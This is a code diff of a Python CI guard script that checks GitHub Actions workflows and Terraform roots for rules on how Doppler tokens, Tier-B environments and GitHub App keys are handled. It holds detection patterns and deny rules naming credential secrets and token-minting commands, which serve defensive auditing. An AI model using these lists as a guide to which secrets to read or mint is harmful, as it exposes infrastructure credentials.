+    r"(?<![A-Za-z0-9_])(?:DOPPLER_TOKEN_WRITE|DOPPLER_TOKEN_GIT_DATA_ROOT|DOPPLER_TOKEN_INNGEST_FLIP_READ)(?![A-Za-z0-9_])",
     re.I)
 g1j_jobs, g1j_bad = [], []
 for j in jobs:
@@ -730,8 +1010,10 @@ for j in jobs:
         # fallback: on an unbound dispatch the Tier-B input resolves empty and the loader fails
         # closed — unless a `doppler-token-legacy` is passed, in which case the legacy arm
         # supplies credentials UNGATED on that dispatch.
-        elif "" in j.arms and any(str((st.get("with") or {}).get("doppler-token-legacy") or "") != ""
-                                  for st in lsteps):
+        # Input names are case-insensitive at the runner (#12158 review SE-1): `Doppler-Token-Legacy:` counts too.
+        # It reads through with_ci() (TD-F4), so the one fold reaches this row too.
+        elif "" in j.arms and any(str(v or "") != ""
+                                  for st in lsteps for v in with_ci(st.get("with"), "doppler-token-legacy")):
             g1j_bad.append("%s -> empty `||` arm while a doppler-token-legacy fallback is passed" % j.id)
     # (#9755 review, fix round 2) The sibling `''`-arm clause, for EVERY `''`-armed job (loader
     # or not — the exposure is the unbound dispatch, not the loader call): an UNCONDITIONAL
@@ -767,6 +1049,62 @@ check("G1j: every job that calls the infra-credentials loader declares a Tier-B 
       len(g1j_jobs) > 0 and g1j_steps == g1j_raw and not g1j_bad,
       "bad=%s jobs=%d steps=%d raw=%d" % (g1j_bad[:8], len(g1j_jobs), g1j_steps, g1j_raw))
 
+# (#10582 G1b PR-B) G1j-ssh — every job that calls `./.github/actions/cf-tunnel-ssh-bridge`
+# MUST declare a LITERAL Tier-B `environment:` (`"${{" not in str(j.env_raw)`, no `''` arm),
+# spell `uses:` canonically (`./.github/actions/cf-tunnel-ssh-bridge`), and pass exact
+# `${{ secrets.DOPPLER_TOKEN_SSH_BRIDGE }}` as `with.doppler-token-ssh-bridge`. No composite
+# action under `.github/actions/` may wrap the bridge. Cross-checked against a broad raw `uses:`
+# regex across both workflows and actions so unnormalized/remote/dropped forms fail closed.
+SSH_BRIDGE_SECRET = "DOPPLER_TOKEN_SSH_BRIDGE"
+G8H_SSH_REF = re.compile(r"secrets\s*(?:\.\s*%s(?![A-Za-z0-9_])|\[\s*['\"]%s['\"]\s*\])" % (SSH_BRIDGE_SECRET, SSH_BRIDGE_SECRET), re.I)
+G8H_SSH_PLAIN = re.compile(r"^\$\{\{\s*secrets\s*\.\s*%s\s*\}\}$" % SSH_BRIDGE_SECRET, re.I)
+G1J_SSH_CANON = "./.github/actions/cf-tunnel-ssh-bridge"
+G1J_SSH_USES = re.compile(r"^[ \t]*-?[ \t]*uses:[ \t]*['\"]?[^\n#]*cf-tunnel-ssh-bridge\b", re.M)
+def _ssh_bridge_target(uses):
+    u = str(uses or "").strip().split("@", 1)[0]
+    if u.startswith("./"):
+        pth = u[2:]
+    else:
+        rm = re.match(r"^[^/\s]+/[^/\s]+/(\.github/.*)$", u)
+        if not rm:
+            return None
+        pth = rm.group(1)
+    pth = posixpath.normpath(pth)
+    return pth[len(".github/"):] if pth.startswith(".github/") else None
+def _is_ssh_bridge_uses(uses):
+    return _ssh_bridge_target(uses) in ("actions/cf-tunnel-ssh-bridge", "actions/cf-tunnel-ssh-bridge/action.yml", "actions/cf-tunnel-ssh-bridge/action.yaml")
+def _is_literal_tier_b(j):
+    return (j.has_env_key and j.arms and len(j.arms) == 1 and j.arms[0] in TIER_B_ENVIRONMENTS
+            and "${{" not in str(j.env_raw))
+g1j_ssh_jobs, g1j_ssh_bad = [], []
+g1j_ssh_steps = 0
+for j in jobs:
+    bsteps = [st for st in j.steps if isinstance(st.get("uses"), str) and _is_ssh_bridge_uses(st["uses"])]
+    if not bsteps:
+        continue
+    g1j_ssh_jobs.append(j.id)
+    g1j_ssh_steps += len(bsteps)
+    if not _is_literal_tier_b(j):
+        g1j_ssh_bad.append("%s cause=non_literal_env (raw=%r arms=%r)" % (j.id, j.env_raw, j.arms))
+    for st in bsteps:
+        if st["uses"].strip().rstrip("/") != G1J_SSH_CANON:
+            g1j_ssh_bad.append("%s cause=non_canonical_uses (%r)" % (j.id, st["uses"]))
+        tok_in = str((st.get("with") or {}).get("doppler-token-ssh-bridge") or "").strip()
+        if not G8H_SSH_PLAIN.match(tok_in):
+            g1j_ssh_bad.append("%s cause=missing_or_wrong_token_input (got=%r)" % (j.id, tok_in[:60]))
+for rel, (doc, _t) in sorted(docs.items()):
+    if rel.startswith("actions" + os.sep) and isinstance(doc, dict):
+        for si, st in enumerate(((doc.get("runs") or {}).get("steps") or []) if isinstance(doc.get("runs"), dict) else []):
+            if isinstance(st, dict) and isinstance(st.get("uses"), str) and _is_ssh_bridge_uses(st["uses"]):
+                g1j_ssh_bad.append("%s::step[%d] cause=composite_wrapper_forbidden (%r)" % (rel, si, st["uses"]))
+g1j_ssh_raw = sum(len(G1J_SSH_USES.findall(text)) for rel, (doc, text) in docs.items()
+                  if rel.startswith("workflows" + os.sep) or rel.startswith("actions" + os.sep))
+check("G1j-ssh: every job calling cf-tunnel-ssh-bridge declares a LITERAL Tier-B `environment:`, uses canonical spelling, "
+      "passes exact secrets.DOPPLER_TOKEN_SSH_BRIDGE, and no composite wraps it [%d bridge jobs; %d bridge steps; %d raw `uses:` lines]"
+      % (len(g1j_ssh_jobs), g1j_ssh_steps, g1j_ssh_raw),
+      len(g1j_ssh_jobs) > 0 and g1j_ssh_steps == g1j_ssh_raw and not g1j_ssh_bad,
+      "bad=%s jobs=%d steps=%d raw=%d" % (g1j_ssh_bad[:8], len(g1j_ssh_jobs), g1j_ssh_steps, g1j_ssh_raw))
+
 # (#9927 D2-2 / #12158, CTO D1b/D1c build pins) — the environment-scoped-name clause. The new
 # write token reaches CI ONLY as the `inngest-cutover` environment secret
 # DOPPLER_TOKEN_INNGEST_CUTOVER_WRITE: its name may appear ONLY in cutover-inngest.yml, ONLY on
@@ -791,6 +1129,46 @@ for rel, (doc, text) in docs.items():
 check("G1k: DOPPLER_TOKEN_INNGEST_CUTOVER_WRITE appears only in cutover-inngest.yml, only on "
       "rollback/resume-gated steps, never in the Tier-B loader (D2-2 env-scoped-name clause)",
       not g1k_bad, g1k_bad[:8])
+
+# (#9294 PR-B) G1l — the deploy-channel family boundary. A workflow job may name the trio only
+# when it declares a LITERAL Tier-B environment: post-migration the narrow loader exports the
+# family as ambient job env, so every legitimate naming site is a job bound to `deploy-channel`
+# (or another Tier-B member). "Names" means ANY occurrence in the job's serialized body — a
+# `secrets.<trio>` bind, a `doppler` read of a trio name, an `env:`/`with:`/`run:` mention — or a
+# workflow-level `env:`/`secrets:`/`on:` block naming the family, which attributes the name to
+# EVERY job in that file. An `${{ }}` environment expression is NOT a literal env: its result
+# arms are parsed per dispatch and a naming job behind one could still resolve a non-Tier-B arm,
+# so expression-env jobs must not name the family at all (cutover-inngest drops it entirely).
+# The lookarounds keep `WEBHOOK_DEPLOY_SECRET_NEXT` (the rotation machinery, excluded) and the
+# `_NOT_SET` placeholder names from matching.
+TRIO_NAMES = DEPLOY_CHANNEL_TRIO_NAMES + SSH_BRIDGE_TRIO_NAMES
+# Case-insensitive: the secrets context resolves case-insensitively, so a lowercase
+# `secrets.webhook_deploy_secret` bind is the same acquisition (structural-enumeration seat,
+# #13006 review). Overcounting lowercase inert text is the safe direction for a boundary guard.
+TRIO_REF = re.compile(r"(?<![A-Za-z0-9_])(?:" + "|".join(re.escape(x) for x in TRIO_NAMES) + r")(?![A-Za-z0-9_])", re.I)
+g1l_bad = []
+for rel, (doc, _t) in sorted(docs.items()):
+    if not isinstance(doc, dict):
+        continue
+    wf_names = bool(TRIO_REF.search(jdump({"env": doc.get("env"), "secrets": doc.get("secrets"),
+                                           "on": doc.get("on") or doc.get(True)})))
+    for j in [x for x in jobs if x.rel == rel]:
+        if not (wf_names or TRIO_REF.search(j.dump)):
+            continue
+        # Literalness is enforced on the RAW value, not the parsed arms: `env_arms` extracts a
+        # quoted literal out of an expression, so `${{ inputs.e || 'deploy-channel' }}` yields the
+        # same single in-set arm as the scalar — while resolving to a caller-controlled or empty
+        # environment at runtime (test-design reviewer P1, structural-enumeration row 17). A job
+        # whose environment is an expression of any shape may not name the family, full stop; the
+        # D-6 cutover expression arms are unaffected because those jobs carry no trio reference.
+        if not _is_literal_tier_b(j):
+            g1l_bad.append(j.id)
+check("G1l: no workflow job names the deploy-channel or ssh-bridge trio unless it declares a LITERAL Tier-B "
+      "environment — a `secrets.<trio>` bind, a `doppler` read of a trio name, or a workflow-level "
+      "`env:`/`secrets:`/`on:` block all count as naming; an `${{ }}` arm expression is not literal "
+      "(its arms could resolve a non-member), and all 6 trio names are TIER_B_NAMES members so a "
+      "prd_terraform `doppler secrets get` outside the loader is separately banned by G1g",
+      not g1l_bad, sorted(set(g1l_bad))[:8])
 
 # AC7b limb 2 — every writer of the shared state bucket is Tier B
 writers = []
@@ -1089,8 +1467,15 @@ def invocations(body):
     """Each `doppler run` invocation's own argument text: from the token up to the ` -- ` separator
     or the end of its (continuation-joined) line. `[^\\n]` in an ERE is a bracket expression
     excluding backslash and the letter n, not "any char but newline", so the slice is taken by
-    index rather than by a negated class."""
-    for line, m in cmd_sites(body, DOPPLER_RUN):
+    index rather than by a negated class.
+
+    FAIL CLOSED ON THE PREFIX (#12742 round 2): every `doppler run` in shell code is an invocation,
+    whatever precedes it (`timeout -k 5 90`, `timeout 1m30s`, `env -u X`, `nice`, `exec`), so a
+    wrapper prefix CMD_POS does not list cannot hide a flagless leg. Only a comment, a heredoc
+    body, an echo/printf argument, or a quoted string not in command position is data.
+    RESIDUAL: a quoted `sh -c 'exec doppler run ...'` behind a non-CMD_POS word is still read as
+    data (the operator prose in quoted messages is indistinguishable from it statically)."""
+    for line, m in cmd_sites(body, DOPPLER_RUN, any_pos=True):
         rest = line[m.end():]
         k = rest.find(" -- ")
         yield line[m.start():m.end() + (k if k != -1 else len(rest))]
@@ -1103,6 +1488,14 @@ def script_targets(body):
         if not p.endswith(".sh"):
             continue
         yield raw, p
+
+def generic_root_bulk_read(inv, script_path):
+    """The one intentional no-preserve invocation: scripts/lib/doppler-read.sh's generic
+    run mode. It injects canonical root config (soleur/prd at its production call sites),
+    where Doppler values must override stale caller env. All prd_terraform/loader-pin uses
+    still require --preserve-env; the mode's behavioral suite pins this exception."""
+    return (script_path == "scripts/lib/doppler-read.sh"
+            and re.match(r"^doppler\s+run\s+-p\s+\"\$_p\"\s+-c\s+\"\$_c\"\s*$", inv.strip()))
 
 missing_flag, unresolved, n_runs, n_scripts = [], [], 0, 0
 for j in tierb:
@@ -1127,10 +1520,12 @@ for j in tierb:
             sbody = open(full, encoding="utf-8", errors="replace").read()
             for inv in invocations(sbody):
                 n_runs += 1
-                if "--preserve-env" not in inv:
+                if "--preserve-env" not in inv and not generic_root_bulk_read(inv, p):
                     missing_flag.append("%s via %s: %s" % (j.id, p, inv.strip()[:60]))
-check("G2a: every `doppler run` reachable from a Tier-B job carries --preserve-env, inline or through "
-      "one level of `bash <repo-path>` [%d invocations, %d scripts resolved]" % (n_runs, n_scripts),
+check("G2a: every `doppler run` reachable from a Tier-B job carries --preserve-env when it reads a "
+      "branch-writable config or protects loader pins (the canonical-root generic bulk-read mode is "
+      "the single pinned exception), inline or through one level of `bash <repo-path>` "
+      "[%d invocations, %d scripts resolved]" % (n_runs, n_scripts),
       not missing_flag, sorted(set(missing_flag))[:8])
 check("G2b: every `bash <repo-path>` a Tier-B job invokes resolves to a tracked script (fail closed)",
       not unresolved, sorted(set(unresolved))[:8])
@@ -1188,15 +1583,29 @@ check("G4a: every `removed` block under the touched roots carries `lifecycle { d
       "a `from` address — without it `removed` is a DELETE [%d blocks over %d .tf files]"
       % (len(removed_blocks), g4_files), g4_files >= 1 and not ungrd, ungrd[:8])
 
-# which workflow applies which root, and with what -target list
+# which workflow applies which root, and with what -target list (including any sibling
+# `terraform plan ... -out=` step in the same job & working-directory whose saved plan
+# is applied by `terraform apply ... <plan>`, rather than relying on prose in the plan step).
 TARGET = re.compile(r"-target=([A-Za-z0-9_]+\.[A-Za-z0-9_]+)(?![\w.\[\"])")
+PLAN_OUT = re.compile(r"(?<![-\w])terraform\s+plan\b[^\n]*-out=")
 root_targets, root_targeted = {}, {}
 for j in jobs:
+    apply_wds = set()
     for s in apply_steps(j):
         wd = step_wd(j, s)
+        apply_wds.add(wd)
         body = CONT.sub(" ", str(s.get("run") or ""))
         root_targets.setdefault(wd, set()).update(TARGET.findall(body))
         root_targeted[wd] = root_targeted.get(wd, False) or ("-target=" in body)
+    if apply_wds:
+        for s in j.steps:
+            wd = step_wd(j, s)
+            if wd not in apply_wds:
+                continue
+            body = CONT.sub(" ", str(s.get("run") or ""))
+            if PLAN_OUT.search(body):
+                root_targets.setdefault(wd, set()).update(TARGET.findall(body))
+                root_targeted[wd] = root_targeted.get(wd, False) or ("-target=" in body)
 
 # EVERY `-target`/`-replace` operand in ANY step of ANY job (plan steps included). `root_targets` above reads only
 # `terraform apply` bodies, but the dispatch jobs name their addresses on a `terraform plan -out=` step and apply the
@@ -1265,6 +1674,11 @@ INTENDED_DESTROYS = {
         "doppler_secret.ghcr_read_token": "#8714 ADR-096 5.4",
         "doppler_service_token.ghcr_minter": "#8714 ADR-096 5.4",
         "doppler_secret.ghcr_minter_doppler_token": "#8714 ADR-096 5.4",
+        "doppler_service_token.inngest_arm_write": "#12158 revoke PR",
+        "github_actions_secret.doppler_token_inngest_arm": "#12158 revoke PR",
+        # Remove these two, and their two `-target=` lines, only after the environment reads 404.
+        "github_repository_environment.fr_s2_probe": "#13946 PR 2",
+        "github_repository_environment_deployment_policy.fr_s2_probe_main": "#13946 PR 2",
     },
 }
 # RETIRED, STATE-ABSENT. A resource block deleted because its resource was already gone: a count-gated throwaway
@@ -1528,7 +1942,11 @@ check("G4e: every step that reads GITHUB_APP_PRIVATE_KEY from Doppler refuses th
 #
 # Three properties, from the ADR's own wording: every MUTATING step carries the guard, no step
 # is ENABLED by it, and the input-validation / interlock / typo-guard steps stay UNCONDITIONAL.
-PLAN_ONLY_JOBS = {"web_host_replace", "git_data_host_replace"}
+# bastion_host_replace (#12879, F5): the bastion replace body (reusable bastion-host-replace.yml); its
+# plan_only notice comes from the unconditional summary step, so no step is ENABLED by the input.
+# inngest_host_replace (#13360): plan_only is the no-go rehearsal that prints the inherited-flag finding,
+# the interlock verdicts, the live id and the exact dispatch command before the operator types the go.
+PLAN_ONLY_JOBS = {"web_host_replace", "git_data_host_replace", "bastion_host_replace", "inngest_host_replace"}
 # The apply is wrapped (`doppler run ... -- terraform apply`), so `terraform apply` is NOT at
 # a command boundary and cmd_sites correctly refuses it. Reuse the census's own APPLY matcher
 # -- the same one G1h derives the state-writer set from -- and add host contact on top.
@@ -1603,14 +2021,7 @@ G6_LOCK_REL = os.path.join("apps", "web-platform", "infra", ".terraform.lock.hcl
 G6_PR_TRIGGERS = {"pull_request", "pull_request_target"}
 
 def g6_triggers(doc):
-    on = doc.get("on") if "on" in doc else doc.get(True)
-    if isinstance(on, str):
-        return {on}
-    if isinstance(on, list):
-        return {str(x) for x in on}
-    if isinstance(on, dict):
-        return {str(k) for k in on}
-    return set()
+    return wf_triggers(doc)
 
 def g6_tier_b(j):
     """Main-only by construction: every `environment:` arm is a main-policied Tier-B environment
@@ -1814,6 +2225,72 @@ check("G6c: no root declares a doppler_secret / doppler_service_token / data dop
 check("G6c2: no terraform_data stores the token -- no `input` naming it and no `triggers_replace` "
       "naming it outside sha256(...)", not g6_bad_c2, g6_bad_c2[:5])
 
+# G6c-ifp (#12158, ADR-241 D3, plan Guard 4) -- no Terraform write into the Tier-B carrier. The project
+# soleur-infra-privileged is filled by the operator (or a relay) so its values never touch state; a stateful
+# doppler_* resource or data block on it in ANY root would put a Tier-B value (or a reader of all of them) into
+# Tier-A-readable state. Same population and type set as G6c (block_bodies over every root's .tf, comment-stripped),
+# a second literal/address pair, and its own row prefix, so the github-app matcher cannot be what reds a mutant.
+# The `.tf.json` twin: tf_files never reads one, so any .tf.json naming a stateful doppler_* type AND the project
+# (by literal or address) reds. Kept although the repo has no .tf.json today (review CS-2): Terraform loads
+# .tf.json and tf_files does not, so dropping this loop would make the first one invisible to every limb above;
+# G6c3 and G7c2 scan .tf.json the same way. Likewise the doppler_config.infra_privileged_* address alternation
+# names no live block: it is the next resource a root would declare on the carrier. The declared limb pins the
+# address pair to the live declarations: a renamed doppler_project/doppler_environment would leave the address
+# matcher stale while it read green.
+G6_IFP_LIT = re.compile(r'"soleur-infra-privileged"')
+G6_IFP_ADDR = re.compile(r"\bdoppler_(?:project\.infra_privileged|environment\.infra_privileged_prd|config\.infra_privileged_[A-Za-z0-9_]+)\b")
+G6_STATEFUL_TEXT = re.compile(r'"%s"' % G6_STATEFUL.pattern[1:-1])
+g6_ifp_bad, g6_ifp_decl = [], set()
+for rel, t in g6_tf:
+    for m, b in block_bodies(t, RES_OPEN) + block_bodies(t, DATA_OPEN):
+        typ, nm = m.group(1), m.group(2)
+        kind = "data" if m.group(0).startswith("data") else "resource"
+        if kind == "resource" and typ == "doppler_project" and nm == "infra_privileged" \
+                and re.search(r'^\s*name\s*=\s*"soleur-infra-privileged"\s*$', b, re.M):
+            g6_ifp_decl.add("doppler_project.infra_privileged")
+        if kind == "resource" and typ == "doppler_environment" and nm == "infra_privileged_prd" \
+                and re.search(r"^\s*project\s*=\s*doppler_project\.infra_privileged\.name\s*$", b, re.M):
+            g6_ifp_decl.add("doppler_environment.infra_privileged_prd")
+        if G6_STATEFUL.match(typ) and (G6_IFP_LIT.search(b) or G6_IFP_ADDR.search(b)):
+            g6_ifp_bad.append("%s %s %s.%s on soleur-infra-privileged" % (rel, kind, typ, nm))
+for r in sorted(tf_root_files):
+    for f in sorted(os.listdir(os.path.join(REPO, r))):
+        if not f.endswith(".tf.json"):
+            continue
+        body = open(os.path.join(REPO, r, f), encoding="utf-8", errors="replace").read()
+        if G6_STATEFUL_TEXT.search(body) and (G6_IFP_LIT.search(body) or G6_IFP_ADDR.search(body)):
+            g6_ifp_bad.append("%s/%s (.tf.json) names a stateful doppler_* type and soleur-infra-privileged" % (r, f))
+G6_IFP_DECL_WANT = {"doppler_project.infra_privileged", "doppler_environment.infra_privileged_prd"}
+check("G6c-ifp: no root declares a doppler_secret / doppler_service_token / data doppler_secret(s) (or a sync, "
+      "webhook, member or integration) on the Tier-B carrier soleur-infra-privileged, by literal or by its "
+      "project/environment/config address, in .tf or .tf.json (ADR-241 D3) [%d .tf files, declared=%s]"
+      % (len(g6_tf), sorted(g6_ifp_decl)),
+      len(g6_tf) >= 1 and g6_ifp_decl == G6_IFP_DECL_WANT and not g6_ifp_bad,
+      "tf=%d missing-declarations=%s bad=%s" % (len(g6_tf), sorted(G6_IFP_DECL_WANT - g6_ifp_decl), g6_ifp_bad[:5]))
+
+# G6c3 (ADR-350, #14422, #14426) -- customer GitHub App signing key (live and retired), App ID, and Gate-A bindings map never enter Terraform state.
+# Scans comment-scrubbed *.tf (catching inline comments, locals, for_each, github_actions_secret,
+# output, terraform_data, doppler_*) AND *.tf.json across all Terraform roots.
+G6_CUST_IDENTITY = re.compile(r'"CUSTOMER_GITHUB_APP_(?:PRIVATE_KEY(?:_RETIRED)?|ID|BINDINGS)"')
+g6_bad_c3 = []
+for r, fl in sorted(tf_root_files.items()):
+    for p in fl:
+        rel = os.path.relpath(p, REPO)
+        scrubbed = hcl_code_only(open(p, encoding="utf-8", errors="replace").read())
+        if G6_CUST_IDENTITY.search(scrubbed):
+            g6_bad_c3.append(rel)
+    root_dir = os.path.join(REPO, r)
+    if os.path.isdir(root_dir):
+        for f in sorted(os.listdir(root_dir)):
+            if not f.endswith(".tf.json"):
+                continue
+            raw = open(os.path.join(root_dir, f), encoding="utf-8", errors="replace").read()
+            if G6_CUST_IDENTITY.search(raw):
+                g6_bad_c3.append("%s/%s" % (r, f))
+check("G6c3: no root declares CUSTOMER_GITHUB_APP_PRIVATE_KEY, CUSTOMER_GITHUB_APP_PRIVATE_KEY_RETIRED, CUSTOMER_GITHUB_APP_ID, or CUSTOMER_GITHUB_APP_BINDINGS in Terraform "
+      "(.tf or .tf.json; customer PEM lives in Tier-B soleur-github-app/prd and prd_retired; ADR-350) [%d .tf files]" % len(g6_tf),
+      len(g6_tf) >= 1 and not g6_bad_c3, g6_bad_c3[:5])
+
 # G6d -- nothing in CI mints a token on the project (runbook R2 is the one, operator-run, mint).
 G6_MINT = re.compile(r"doppler\s+(?:configs\s+tokens|service-tokens)\s+create\b")
 g6_bad_d = []
@@ -1836,7 +2313,9 @@ check("G6d: no workflow, action or reachable script mints a Doppler token on sol
 # for every possible HCL or shell spelling (a `local-exec` provisioner, a `data "external"`, a
 # remote module, an out-of-tree root, an inline `sh -c` mint). The boundary that holds for those is
 # the one ADR-241 D2/D11 state: the main-only environment policy plus review of main.
-G7_LIT = re.compile(r'"soleur-infra-app"')
+G7_PROJECTS = ("soleur-infra-app", "soleur-deploy-channel", "soleur-r2-account-tokens", "soleur-ssh-bridge")
+G7_NAMES = ", ".join(G7_PROJECTS)
+G7_LIT = re.compile(r'"(?:%s)"' % "|".join(G7_PROJECTS))
 # Doppler resource types that hold a value, mint a credential, grant a reader or copy values out. The
 # G6 set (which also fails a stateful resource with NO project) plus the types that only matter when
 # they name this project.
@@ -1848,26 +2327,42 @@ G7_EXTRA = re.compile(r"^doppler_(?:rotated_secret_[a-z_]+|service_account(?:_id
 G7_PLAIN_PROJECT = re.compile(r'^(?:"[A-Za-z0-9_-]+"|doppler_(?:project|config|environment)\.[A-Za-z0-9_]+\.(?:name|project))$')
 g7_bad_c = []
 g7_blocks = []
+# (#13627 review) G7k reads lifecycle blocks from a SCRUBBED body: comments and heredoc bodies blanked
+# (hcl_code_only) and every brace inside a quoted string blanked, so `description = "see {issue"` cannot
+# carry a block's end into the next resource and heredoc text cannot pass for a lifecycle block. Same
+# length as the original, so block boundaries come from the scrubbed text and G7c still reads the original.
+def g7_scrub(text):
+    return re.sub(r'"(?:[^"\\\n]|\\.)*"', lambda m: m.group(0).replace("{", " ").replace("}", " "), hcl_code_only(text))
+g7_code = {}
 for rel, t in g6_tf:
     t = re.sub(r"/\*.*?\*/", "", t, flags=re.S)  # block comments are not HCL; g6_code strips whole-line # and // only
-    for m, b in block_bodies(t, RES_OPEN) + block_bodies(t, DATA_OPEN):
+    sc = g7_scrub(t)
+    for m, b in block_bodies(sc, RES_OPEN, src=t) + block_bodies(sc, DATA_OPEN, src=t):
         g7_blocks.append((rel, "data" if m.group(0).startswith("data") else "resource", m.group(1), m.group(2), b))
-g7_tainted = {"doppler_project.%s" % nm for _r, kind, typ, nm, b in g7_blocks
-              if kind == "resource" and typ == "doppler_project"
-              and re.search(r'^\s*name\s*=\s*"soleur-infra-app"\s*(?:(?:#|//).*)?$', b, re.M)}
-g7_declared = bool(g7_tainted)
+        g7_code[(rel, m.group(1), m.group(2))] = sc[m.end():m.end() + len(b)]
+g7_declared = {p for p in G7_PROJECTS
+               if any(kind == "resource" and typ == "doppler_project"
+                      and re.search(r'^\s*name\s*=\s*"%s"\s*(?:(?:#|//).*)?$' % re.escape(p), b, re.M)
+                      for _r, kind, typ, nm, b in g7_blocks)}
 # The tainted address set is derived from the declaring block, so a renamed label or an environment/config
-# aliasing the project does not leave a reference the guard cannot see.
-while True:
-    grown = set()
-    for _r, kind, typ, nm, b in g7_blocks:
-        addr = "doppler_%s.%s" % (typ[len("doppler_"):], nm)
-        if kind == "resource" and typ in ("doppler_environment", "doppler_config") and addr not in g7_tainted \
-           and (G7_LIT.search(b) or re.search(r"\b(?:%s)\b" % "|".join(re.escape(a) for a in g7_tainted), b)):
-            grown.add(addr)
-    if not grown:
-        break
-    g7_tainted |= grown
+# aliasing the project does not leave a reference the guard cannot see. One resolver, called with every G7
+# project for G7c and with one project at a time for G7k, so both rows read the same membership.
+def g7_resolve(projects):
+    lit = re.compile(r'"(?:%s)"' % "|".join(re.escape(p) for p in projects))
+    tainted = {"doppler_project.%s" % nm for _r, kind, typ, nm, b in g7_blocks
+               if kind == "resource" and typ == "doppler_project"
+               and re.search(r'^\s*name\s*=\s*"(?:%s)"\s*(?:(?:#|//).*)?$' % "|".join(re.escape(p) for p in projects), b, re.M)}
+    while True:
+        grown = set()
+        for _r, kind, typ, nm, b in g7_blocks:
+            addr = "doppler_%s.%s" % (typ[len("doppler_"):], nm)
+            if kind == "resource" and typ in ("doppler_environment", "doppler_config") and addr not in tainted \
+               and (lit.search(b) or (tainted and re.search(r"\b(?:%s)\b" % "|".join(re.escape(a) for a in tainted), b))):
+                grown.add(addr)
+        if not grown:
+            return tainted
+        tainted |= grown
+g7_tainted = g7_resolve(G7_PROJECTS)
 g7_addr = re.compile(r"\b(?:%s)\b" % "|".join(re.escape(a) for a in sorted(g7_tainted))) if g7_tainted else None
 for rel, kind, typ, nm, b in g7_blocks:
     if not (G6_STATEFUL.match(typ) or G7_EXTRA.match(typ)):
@@ -1880,16 +2375,82 @@ for rel, kind, typ, nm, b in g7_blocks:
     pm = re.search(r"^\s*project\s*=\s*(.+?)\s*(?:(?:#|//).*)?$", b, re.M)
     if not pm or not G7_PLAIN_PROJECT.match(pm.group(1)):
         g7_bad_c.append("%s %s %s.%s project is not a literal or a Doppler resource reference" % (rel, kind, typ, nm))
-# `.tf.json` is not read by tf_files (and terraform fmt ignores it): refuse any that names the project.
+# `.tf.json` is not read by tf_files (and terraform fmt ignores it): refuse any that names the
+# project, AND refuse one that co-declares a github_* secret/variable resource type and the
+# deploy-channel surface -- the G7c2 seed spelled in JSON, which no resource-block limb ever
+# parses. That second hit lands in g7_bad_gha so the row whose prose describes the bypass is
+# the one that reports it. G7_DC_SEED and G7_GHA_TEXT are defined here so this loop and the
+# G7c2 limbs below share them; G7_GHA_TEXT is the text-search twin of the ^$-anchored G7_GHA.
+# The `(?<![A-Za-z0-9])` lookbehind on deploy[-_]channel keeps `redeploy-channel` /
+# `undeploy_channel` text inside a matching body out. `\b` would be wrong here: `_` is a
+# word character, so `\b` would also exclude the idiomatic prefixed label
+# `prd_deploy_channel`/`x_deploy_channel` (word-char before `deploy`), re-opening the
+# sibling-file seed path. Excluding only alphanumerics keeps every prefixed label matching
+# (`...deploy_channel...`, `"deploy-channel"`, `prd_deploy_channel`), and a
+# `github_repository_environment` resource's own label is out of the seed limb's window
+# anyway because that limb only reads bodies of G7_GHA-TYPE resources.
+G7_DC_SEED = re.compile(r"(?<![A-Za-z0-9])deploy[-_]channel|DOPPLER_TOKEN_DEPLOY_CHANNEL", re.I)
+G7_SSH_SEED = re.compile(r"(?<![A-Za-z0-9])ssh[-_]bridge|DOPPLER_TOKEN_SSH_BRIDGE", re.I)
+G7_GHA_TEXT = re.compile(r"github_(?:actions|dependabot|codespaces)_\w*(?:secret|variable)")
+g7_bad_gha = []
 for r in sorted(tf_root_files):
     for f in sorted(os.listdir(os.path.join(REPO, r))):
-        if f.endswith(".tf.json") and "soleur-infra-app" in open(os.path.join(REPO, r, f), encoding="utf-8", errors="replace").read():
-            g7_bad_c.append("%s/%s names the project" % (r, f))
-check("G7c: soleur-infra-app is declared (project, name soleur-infra-app) and no root declares a stateful "
-      "doppler_* resource on it, through any alias of its project/environment/config (or one whose project "
-      "cannot be shown to be another project) [%d .tf files, declared=%s, %d tainted addresses]"
-      % (len(g6_tf), g7_declared, len(g7_tainted)),
-      len(g6_tf) >= 1 and g7_declared and not g7_bad_c, "tf=%d bad=%s" % (len(g6_tf), g7_bad_c[:5]))
+        if not f.endswith(".tf.json"):
+            continue
+        body = open(os.path.join(REPO, r, f), encoding="utf-8", errors="replace").read()
+        if any(p in body for p in G7_PROJECTS):
+            g7_bad_c.append("%s/%s names a narrow D11 project" % (r, f))
+        if G7_GHA_TEXT.search(body) and (G7_DC_SEED.search(body) or G7_SSH_SEED.search(body)):
+            g7_bad_gha.append("%s/%s (a .tf.json co-declares a github_* secret/variable and a "
+                              "narrow carrier surface)" % (r, f))
+check("G7c: each narrow D11 project is declared (%s; #9294 adds the second, #13623 the third, #10582 the fourth) "
+      "and no root declares a stateful doppler_* resource on any of them, through any alias of its "
+      "project/environment/config (or one whose project cannot be shown to be another project) "
+      "[%d .tf files, declared=%s, %d tainted addresses]"
+      % (G7_NAMES, len(g6_tf), sorted(g7_declared), len(g7_tainted)),
+      len(g6_tf) >= 1 and g7_declared == set(G7_PROJECTS) and not g7_bad_c, "tf=%d bad=%s" % (len(g6_tf), g7_bad_c[:5]))
+
+# G7c2 (#9294 review round 1 + fix round, ADR-241 D11) -- two limbs around the same hazard:
+# a TF-written GitHub secret lands its plaintext in Tier-A-readable state, or TF-seeds the
+# env secret the tier move routes DOPPLER_TOKEN_DEPLOY_CHANNEL through (the settled decision
+# puts it on the environment via `gh secret set --env`, never .tf).
+#   narrow-file    a file that DECLARES a narrow D11 project is the carrier's own manifest:
+#                  NO github_actions_* / github_dependabot_* / github_codespaces_* secret or
+#                  variable resource may be declared there at ANY scope -- repo, environment,
+#                  organization or user (the first draft named only the repo/environment
+#                  spellings and left the `organization_` types unmatched; fix round 2 adds
+#                  the codespaces family, whose plaintext_value is the same state/seed bypass).
+#   seed-anywhere  in ANY scanned .tf file, a member of the same family whose body names the
+#                  deploy-channel surface (the `deploy-channel` environment literal, a
+#                  `...deploy_channel...` label reference, or DOPPLER_TOKEN_DEPLOY_CHANNEL)
+#                  TF-seeds the env secret from a sibling file the narrow-file limb never
+#                  inspects. This is deliberately NOT a blanket repo ban: repo-level
+#                  `github_actions_secret` is the legitimate publication shape elsewhere
+#                  (anthropic-ci-key.tf, cf-pages.tf, web-arm-write-token.tf).
+# The `.tf.json` twin of the seed limb lives in the refusal loop above: the JSON spelling is
